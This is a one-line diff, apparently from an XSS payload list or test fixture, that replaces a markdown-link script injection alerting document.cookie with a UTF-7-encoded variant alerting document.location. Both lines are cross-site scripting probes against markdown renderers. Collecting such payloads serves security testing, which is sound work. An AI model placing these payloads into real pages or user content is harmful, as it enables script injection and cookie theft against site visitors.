@@ -1,1 +1,1 @@
-[XSS](“><<script>alert(document.cookie);//<</script>)
+[XSS](+ACIAPgA8-script+AD4-alert(document.location)+ADw-/script+AD4APAAi-)
